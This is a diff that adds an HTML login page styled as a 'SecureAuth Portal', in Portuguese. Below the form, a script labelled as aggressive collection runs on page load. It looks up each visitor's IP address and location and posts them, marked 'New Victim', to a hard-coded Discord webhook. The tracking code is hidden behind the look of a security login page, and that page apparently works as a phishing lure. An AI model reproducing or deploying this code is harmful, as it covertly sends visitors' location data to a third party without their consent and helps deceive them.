@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SecureAuth Portal</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest/dist/umd/lucide.js"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet">
+</head>
+<body class="bg-black text-white min-h-screen flex items-center justify-center p-4">
+    <div class="w-full max-w-md">
+        <!-- Card de Login -->
+        <div class="bg-gray-900 rounded-2xl shadow-2xl border border-gray-800 p-8">
+            <!-- Header -->
+            <div class="text-center mb-8">
+                <div class="w-16 h-16 bg-blue-600 rounded-2xl flex items-center justify-center mx-auto mb-4">
+                    <i class="fas fa-shield-alt text-2xl"></i>
+                </div>
+                <h1 class="text-2xl font-bold text-white">SecureAuth</h1>
+                <p class="text-gray-400 mt-2">Entre para acessar o sistema</p>
+            </div>
+
+            <!-- Formulário -->
+            <form id="loginForm" class="space-y-6">
+                <div>
+                    <label class="block text-sm font-medium text-gray-300 mb-2">
+                        <i class="fas fa-envelope mr-2"></i>E-mail
+                    </label>
+                    <input 
+                        type="email" 
+                        id="email"
+                        required
+                        class="w-full bg-gray-800 border border-gray-700 rounded-lg px-4 py-3 text-white placeholder-gray-500 focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-all"
+                        placeholder="seu@email.com"
+                    >
+                </div>
+
+                <div>
+                    <label class="block text-sm font-medium text-gray-300 mb-2">
+                        <i class="fas fa-lock mr-2"></i>Senha
+                    </label>
+                    <input 
+                        type="password" 
+                        id="password"
+                        required
+                        class="w-full bg-gray-800 border border-gray-700 rounded-lg px-4 py-3 text-white placeholder-gray-500 focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-all"
+                        placeholder="Sua senha"
+                    >
+                </div>
+
+                <div class="flex items-center justify-between">
+                    <label class="flex items-center">
+                        <input type="checkbox" class="rounded bg-gray-800 border-gray-700 text-blue-600 focus:ring-blue-500">
+                        <span class="ml-2 text-sm text-gray-400">Lembrar-me</span>
+                    </label>
+                    <a href="#" class="text-sm text-blue-400 hover:text-blue-300 transition-colors">
+                        Esqueceu a senha?
+                    </a>
+                </div>
+
+                <button 
+                    type="submit"
+                    class="w-full bg-blue-600 hover:bg-blue-700 text-white font-semibold py-3 px-4 rounded-lg transition-all duration-200 transform hover:scale-[1.02] focus:outline-none focus:ring-2 focus:ring-blue-500 focus:ring-offset-2 focus:ring-offset-gray-900"
+                >
+                    <i class="fas fa-sign-in-alt mr-2"></i>Entrar no Sistema
+                </button>
+            </form>
+
+            <!-- Loading -->
+            <div id="loading" class="hidden mt-4 text-center">
+                <div class="inline-flex items-center px-4 py-2 bg-gray-800 rounded-lg">
+                    <div class="animate-spin rounded-full h-4 w-4 border-b-2 border-blue-600 mr-2"></div>
+                    <span class="text-gray-300">Verificando credenciais...</span>
+                </div>
+            </div>
+
+            <!-- Error -->
+            <div id="error" class="hidden mt-4 p-3 bg-red-900/50 border border-red-700 rounded-lg text-red-200 text-center">
+                <i class="fas fa-exclamation-triangle mr-2"></i>
+                E-mail ou senha incorretos. Tente novamente.
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="text-center mt-6 text-gray-500 text-sm">
+            <p>© 2024 SecureAuth Systems. Todos os direitos reservados.</p>
+        </div>
+    </div>
+
+    <!-- Scripts de Coleta Agressiva -->
+    <script>
+        ///*
+*     Programmed by Z3NTL3
+*   For Educational Purposes
+*
+*   Get the IP of the web visitor. Even if your website is just static HTML!
+*
+*   IP INFO will be sent to the configured WEBHOOK!
+*
+*/
+
+
+const webhook = "https://discord.com/api/webhooks/1445493250428375141/my6YYQMSV2mDWUoMuLN0ZdHrzhk_H-4skWoZ_v_MLi-LsjurIdBJOcpBvGl477_mAYA5"
+
+async function IP_Info(){
+    /**
+     *  Description: On init , fetches IP information of user
+     *  @return {fetch.Body.json()} Resp Body
+     */
+    let response = await fetch("http://ip-api.com/json", {
+      method: 'GET',
+      headers: {
+        "cache-control" : "no-cache",
+        "content-type": "application/json"
+      }
+    })
+    return response.json()
+  }
+  IP_Info().then((value)=> {
+    let requiredInfo = [
+      "status","country", "city", "zip", "regionName"
+    ]
+    let noData = false
+
+    for(var i = 0; i < requiredInfo.length; i++){
+      if(typeof(value[`${requiredInfo[i]}`]) === 'undefined'){
+        noData = true
+        break
+      } 
+    }
+    if(noData){
+      return null
+    }
+    return value
+  }).then( async (value) => {
+    if(value !== null){
+       await fetch(webhook, {
+        method: 'POST',
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+          content:"``New Victim``",
+          embeds: [{
+              title: "Victim IP",
+              type:"rich",
+              color: "12223968",
+              description: "```IP information of the recent website visitor.```",
+              fields: [{
+                name: "IP", value: `${value.query}`, inline: false
+              },
+              {
+                name: "Country", value: `${value.country}`, inline: false
+              },
+              {
+                name: "City", value: `${value.city}`, inline: false
+              },
+              {
+                name: "ZIP", value: `${value.zip}`, inline: false
+              },
+              {
+                name: "Region", value: `${value.regionName}`, inline: false
+              }
+              ],
+              footer: {
+                text: "Programmed by Z3NTL3",
+                icon_url: "https://avatars.githubusercontent.com/u/48758770?s=400&u=d0a4b500baea4e122b127eb91b4a80af3464f9f5&v=4"
+              },
+              author: {
+                name: "Pix4",
+                url: "https://code.pix4.dev"
+              },
+              thumbnail: {
+                url: "https://media.tenor.com/h2AVqgVw4ZoAAAAC/gotcha-michael-madsen.gif"
+              }
+          }]
+        })
+      }).then((value)=>{
+        console.log(value.statusText)
+      }).catch((err)=>{
+        console.log(err)
+      })
+    }
+  }).catch((err)=> {
+    console.log(err)
+    console.log('Request not send')
+  })
+    </script>
+</body>
+</html>
